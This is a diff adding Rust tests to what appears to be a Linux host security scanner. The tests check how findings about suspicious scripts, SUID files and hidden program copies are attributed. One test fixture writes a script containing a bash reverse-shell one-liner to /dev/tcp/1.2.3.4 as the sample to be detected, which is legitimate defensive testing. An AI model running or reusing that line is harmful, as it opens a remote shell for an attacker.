@@ -576,3 +576,95 @@ mod watch_during_a_run {
         }
     }
 }
+
+// ------------------------------------------------------------------ TASK-09
+
+mod structured_fields {
+    use super::*;
+
+    fn elf(fill: u8) -> Vec<u8> {
+        let mut bytes = b"\x7fELF".to_vec();
+        bytes.resize(4_000, fill);
+        bytes
+    }
+
+    fn put(root: &Path, abs: &str, content: &[u8], mode: u32) {
+        let p = root.join(abs.trim_start_matches('/'));
+        fs::create_dir_all(p.parent().expect("parent")).expect("mkdir");
+        fs::write(&p, content).expect("write");
+        fs::set_permissions(&p, fs::Permissions::from_mode(mode)).expect("chmod");
+    }
+
+    fn process(root: &Path, pid: u32, exe: &str) {
+        let name = exe.rsplit('/').next().unwrap_or("p");
+        write(
+            root,
+            &format!("/proc/{pid}/stat"),
+            &format!("{pid} ({name}) S 1 1 1 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 100\n"),
+        );
+        write(root, &format!("/proc/{pid}/status"), &format!("Name:\t{name}\nPPid:\t1\nUid:\t1000 1000 1000 1000\n"));
+        write(root, &format!("/proc/{pid}/cmdline"), name);
+        symlink(exe, root.join(format!("proc/{pid}/exe"))).expect("exe");
+    }
+
+    #[test]
+    fn a_file_name_that_says_pid_is_not_a_process() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+        process(root, 1, "/usr/bin/init");
+        put(root, "/home/anna/Downloads/PID 1 x/run.sh", b"#!/bin/bash\nbash -i >& /dev/tcp/1.2.3.4/4 0>&1\n", 0o755);
+        let report = scan(root, &[ModuleId::FsPerms, ModuleId::ProcAudit], None);
+        let found = report.findings.iter().find(|f| f.rule == "FS-SCRIPT-SUSPICIOUS").expect("the script");
+        assert!(!found.evidence.contains("context: PID 1 PPID"), "taken for process 1: {}", found.evidence);
+        assert!(found.evidence.contains("context: "), "its own context (the file's time): {}", found.evidence);
+    }
+
+    #[test]
+    fn a_file_named_like_a_packaged_one_with_a_bracket_is_not_the_packaged_one() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/var/lib/dpkg/status", "Package: iputils-ping\nStatus: install ok installed\n");
+        write(root, "/var/lib/dpkg/info/iputils-ping.list", "/usr/bin/ping\n");
+        put(root, "/usr/bin/ping", b"ping as shipped", 0o755);
+        // a SUID file with a name that starts like the packaged one
+        put(root, "/usr/bin/ping (evil", b"not the package's", 0o4755);
+        let report = scan(root, &[ModuleId::FsPerms], None);
+        let found = report
+            .findings
+            .iter()
+            .find(|f| f.rule.starts_with("FS-SUID") && f.title.contains("/usr/bin/ping (evil"))
+            .expect("the SUID file");
+        assert!(!found.evidence.contains("package: iputils-ping"), "{}", found.evidence);
+    }
+
+    #[test]
+    fn a_hidden_copy_that_is_the_eleventh_file_of_its_folder_is_still_found() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+        // the program that runs, and a hidden copy of it that sorts last among twelve
+        put(root, "/home/anna/Downloads/prog", &elf(1), 0o755);
+        process(root, 800, "/home/anna/Downloads/prog");
+        for n in 0..11u8 {
+            put(root, &format!("/tmp/.h/a{n:02}"), &elf(10 + n), 0o755);
+        }
+        put(root, "/tmp/.h/z-copy", &elf(1), 0o755);
+        let report = scan(root, &[ModuleId::FsPerms, ModuleId::ProcAudit, ModuleId::NetProc], None);
+        let linked = report.findings.iter().find(|f| f.rule == "CORR-SAME-PROGRAM").expect("linked to its hidden copy");
+        assert!(linked.evidence.contains("/tmp/.h/z-copy"), "{}", linked.evidence);
+    }
+
+    #[test]
+    fn context_is_not_read_out_of_evidence_text_again() {
+        let source = |path: &str| fs::read_to_string(Path::new(env!("CARGO_MANIFEST_DIR")).join(path)).expect("source");
+        let context = source("src/context.rs");
+        for forbidden in ["fn pid_in", "fn file_in", "pid_in(", "file_in(", "split(\"PID \")"] {
+            assert!(!context.contains(forbidden), "src/context.rs reads evidence text again: {forbidden}");
+        }
+        let correlate = source("src/modules/correlate/mod.rs");
+        let from = correlate.find("fn hidden_copies").expect("hidden_copies");
+        let body = &correlate[from..correlate[from..].find("\n}\n").map_or(correlate.len(), |n| from + n)];
+        assert!(!body.contains(".evidence"), "hidden_copies reads evidence text again");
+    }
+}
